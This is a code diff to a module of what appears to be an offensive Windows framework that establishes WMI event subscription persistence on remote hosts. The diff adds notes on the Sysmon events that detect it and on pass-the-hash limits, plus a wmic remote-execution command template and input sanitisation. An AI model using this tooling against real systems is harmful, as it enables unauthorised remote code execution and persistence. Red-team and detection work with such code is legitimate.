@@ -26,6 +26,10 @@ OPSEC considerations:
     - **HIGH**: Creates persistent WMI objects that survive reboots.
     - WMI subscription creation is logged (Event ID 5861 in
       WMI-Activity operational log).
+    - **Sysmon Event 19** (WmiEventFilter activity detected),
+      **Event 20** (WmiEventConsumer activity detected), and
+      **Event 21** (WmiEventConsumerToFilter activity detected)
+      will fire on creation of subscription components.
     - Persistent WMI objects are enumerable via WMI queries.
     - Defender and EDR products increasingly monitor WMI subscriptions.
     - The created objects persist until manually removed.
@@ -33,6 +37,15 @@ OPSEC considerations:
 Prerequisites:
     - Valid credentials for an account in the remote Administrators group.
     - WMI/DCOM accessible (port 135 + dynamic RPC ports).
+
+NTLM hash authentication:
+    - NTLM hash-based auth is completely non-functional for WMI event
+      subscription creation via PowerShell CIM cmdlets.  The CIM session
+      requires a ``PSCredential`` with a plaintext password.  When only
+      NTLM_HASH is set, the wmic fallback is used, which only performs a
+      simple ``process call create`` (NOT a real event subscription).
+      For true pass-the-hash WMI subscriptions, use Impacket or prior
+      credential injection (``sekurlsa::pth``).
 
 MITRE ATT&CK:
     - T1546.003 (Event Triggered Execution: WMI Event Subscription)
@@ -62,6 +75,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -183,7 +197,10 @@ _PS_QUERY_SUBSCRIPTIONS = (
     '"'
 )
 
-# wmic-based one-shot execution (fallback)
+# wmic-based one-shot execution (fallback).
+# NOTE: This is NOT a real WMI event subscription -- it is a simple
+# "process call create" for quick execution when only hash auth is
+# available.  True event subscriptions require PowerShell CIM cmdlets.
 _WMIC_EVENT_CREATE = (
     'wmic /node:"{host}" /user:"{domain}\\{username}" '
     '/password:"{password}" process call create "{command}"'
@@ -236,12 +253,16 @@ class WMIEventSubModule(BaseModule):
     required_privileges: list[str] = ["Administrator"]
     required_access = RequiredAccess.REMOTE_WMI
     opsec_rating = OpsecRating.HIGH
+    # OPSEC: WMI event subscriptions are detected by Sysmon Event 19/20/21
     opsec_artifacts = [
         "WMI Event Filter created (root/subscription)",
         "CommandLineEventConsumer created (root/subscription)",
         "Filter-to-Consumer Binding created (root/subscription)",
         "IntervalTimerInstruction created (root/cimv2)",
         "WMI-Activity Event ID 5861 logged",
+        "Sysmon Event 19 (WmiEventFilter activity detected)",
+        "Sysmon Event 20 (WmiEventConsumer activity detected)",
+        "Sysmon Event 21 (WmiEventConsumerToFilter activity detected)",
         "Periodic process creation on target",
     ]
     reliability = Reliability.STABLE
@@ -429,6 +450,14 @@ class WMIEventSubModule(BaseModule):
         if not password and not ntlm_hash:
             return ModuleResult.failure(
                 error="Either PASSWORD or NTLM_HASH must be provided"
+            )
+
+        # Sanitize user-provided inputs
+        try:
+            command = sanitize_command_arg(command)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Command sanitization failed: {exc}"
             )
 
         # Generate component names
@@ -773,16 +802,24 @@ class WMIEventSubModule(BaseModule):
         domain: str,
         command: str,
     ) -> dict[str, Any]:
-        """Fallback: create subscription via wmic process call.
+        """Fallback: "quick exec" via wmic process call create.
 
-        This is a simplified approach that only executes the command once
-        (not a true persistent subscription) when hash-based auth is used
-        without password.
+        WARNING: This is NOT a real WMI event subscription.  It only
+        performs a one-shot ``Win32_Process.Create()`` call via wmic.exe.
+        A true persistent event subscription requires PowerShell CIM
+        cmdlets with a plaintext password (see ``_create_subscription_ps``).
+
+        This fallback exists for hash-based auth scenarios where the
+        operator has already injected credentials into the session.
+        The command executes once and does not persist across reboots.
 
         Returns:
             dict with ``success`` (bool) and ``error`` (str).
         """
         try:
+            # NOTE: This uses "process call create", NOT event subscription.
+            # wmic.exe does not support creating WMI event subscriptions.
+            # This is a one-shot execution fallback only.
             wmic_cmd = _WMIC_EVENT_CREATE.format(
                 host=host, domain=domain,
                 username=username,
